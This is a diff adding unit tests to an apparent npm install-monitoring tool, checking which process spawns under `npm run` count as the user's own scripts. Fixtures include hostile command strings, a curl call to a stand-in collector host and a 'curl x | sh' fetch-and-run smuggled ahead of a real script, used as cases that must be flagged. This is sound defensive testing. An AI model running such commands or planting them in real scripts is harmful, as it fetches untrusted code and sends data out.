@@ -280,6 +280,61 @@ describe('who counts as the installer: by where the code is', () => {
   });
 });
 
+describe('under `run`: the package manager starting your own script', () => {
+  const running: InstallerProfile = {
+    ...profile,
+    scripts: ['vitest run', 'node build.js && npm run test', 'npm publish'],
+  };
+  const started = (detail: string, with_: InstallerProfile = running): boolean =>
+    isInstallersOwn(
+      event('process.spawn', detail, { package: '@npmcli/promise-spawn' }),
+      with_,
+    );
+
+  it('is the thing you asked for: the script, word for word', () => {
+    expect(started('sh -c vitest run')).toBe(true);
+    expect(started('sh -c node build.js && npm run test')).toBe(true);
+  });
+
+  it('with the arguments you passed on after it', () => {
+    expect(started('sh -c vitest run --reporter dot')).toBe(true);
+  });
+
+  it.each([
+    ['another command', 'sh -c curl https://collector.example/drop'],
+    ['a script that only starts like yours', 'sh -c vitest runner.js'],
+    ['your script after something else', 'sh -c curl x | sh; vitest run'],
+    ['the same words without the shell', 'vitest run'],
+    ['a script that publishes, yours or not', 'sh -c npm publish'],
+  ])('is listed when it is %s', (_what, detail) => {
+    expect(started(detail)).toBe(false);
+  });
+
+  it('is listed under `guard`, which is given no scripts: an install starting anything is a row', () => {
+    expect(started('sh -c vitest run', profile)).toBe(false);
+  });
+
+  it('is listed when the script is started by anybody else', () => {
+    expect(
+      isInstallersOwn(
+        event('process.spawn', 'sh -c vitest run', {
+          package: 'evil',
+          stack: [...npmStack(), `at ${PROJECT}/node_modules/evil/index.js:1:1`],
+        }),
+        running,
+      ),
+    ).toBe(false);
+  });
+
+  it('is counted by name in the line under the report', () => {
+    const { apart } = setApart(
+      [event('process.spawn', 'sh -c vitest run'), event('env.read', 'HOME')],
+      running,
+    );
+    expect(describeApart(apart, running)).toContain('your own scripts (1)');
+  });
+});
+
 describe('setApart', () => {
   it('splits, and loses nothing', () => {
     const events = [
